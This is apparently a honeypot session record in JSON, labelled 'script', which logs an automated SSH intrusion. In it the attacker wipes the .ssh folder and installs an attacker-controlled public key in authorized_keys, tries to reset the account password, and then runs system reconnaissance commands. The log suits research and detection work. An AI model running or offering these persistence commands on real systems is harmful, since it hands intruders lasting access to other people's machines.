@@ -1,0 +1,191 @@
+{
+ "session_id": "cowrie-0f10c34e1d72-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1751050872.780274,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "cd ~; chattr -ia .ssh; lockr -ia .ssh",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "cd ~ && rm -rf .ssh && mkdir .ssh && echo \"ssh-rsa AAAAB3NzaC1yc2EAAAABJQAAAQEArDp4cun2lhr4KUhBGE7VvAcwdli2a8dbnrTOrbMz1+5O73fcBOx8NVbUT0bUanUV9tJ2/9p7+vD0EpZ3Tz/+0kX34uAx1RV/75GVOmNx+9EuWOnvNoaJe0QXxziIg9eLBHpgLMuakb5+BgTFB+rKJAw9u9FSTDengvS8hX1kNFS4Mjux0hJOK8rvcEmPecjdySYMb66nylAKGwCEE6WEQHmd1mUPgHwGQ0hWCwsQk13yCGPK5w6hYp5zYkFnvlC8hGmd4Ww+u97k6pfTGTUbJk14ujvcD9iUKQTTWYYjIIu5PmUux5bsZ0R4WFwdIe6+i6rBLAsPKgAySVKPRK+oRw== mdrfckr\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~",
+   "t_start": 2.7077691555023193,
+   "t_enter": 2.7077691555023193,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "cat /proc/cpuinfo | grep name | wc -l",
+   "t_start": 15.24156904220581,
+   "t_enter": 15.24156904220581,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "echo -e \"secret\\nGSsxAV2vIEZI\\nGSsxAV2vIEZI\"|passwd|bash",
+   "t_start": 17.834042072296143,
+   "t_enter": 17.834042072296143,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "Changing password for ubuntu.\nCurrent password: ",
+   "t_start": 17.835991144180298,
+   "t_enter": 17.835991144180298,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "echo \"secret\\nGSsxAV2vIEZI\\nGSsxAV2vIEZI\\n\"|passwd",
+   "t_start": 19.86625099182129,
+   "t_enter": 19.86625099182129,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "cat /proc/cpuinfo | grep name | head -n 1 | awk '{print $4,$5,$6,$7,$8,$9;}'",
+   "t_start": 22.836068153381348,
+   "t_enter": 22.836068153381348,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "free -m | grep Mem | awk '{print $2 ,$3, $4, $5, $6, $7}'",
+   "t_start": 26.989578008651733,
+   "t_enter": 26.989578008651733,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "ls -lh $(which ls)",
+   "t_start": 29.71279501914978,
+   "t_enter": 29.71279501914978,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "which ls",
+   "t_start": 29.71383810043335,
+   "t_enter": 29.71383810043335,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "crontab -l",
+   "t_start": 32.14290809631348,
+   "t_enter": 32.14290809631348,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "w",
+   "t_start": 34.329307079315186,
+   "t_enter": 34.329307079315186,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "uname -m",
+   "t_start": 36.83893013000488,
+   "t_enter": 36.83893013000488,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "cat /proc/cpuinfo | grep model | grep name | wc -l",
+   "t_start": 38.822108030319214,
+   "t_enter": 38.822108030319214,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "top",
+   "t_start": 41.21199107170105,
+   "t_enter": 41.21199107170105,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "uname",
+   "t_start": 43.712016105651855,
+   "t_enter": 43.712016105651855,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "uname -a",
+   "t_start": 45.74018311500549,
+   "t_enter": 45.74018311500549,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "whoami",
+   "t_start": 50.287769079208374,
+   "t_enter": 50.287769079208374,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "lscpu | grep Model",
+   "t_start": 55.18113303184509,
+   "t_enter": 55.18113303184509,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "df -h | head -n 2 | awk 'FNR == 2 {print $2;}'",
+   "t_start": 57.77414798736572,
+   "t_enter": 57.77414798736572,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "script"
+}
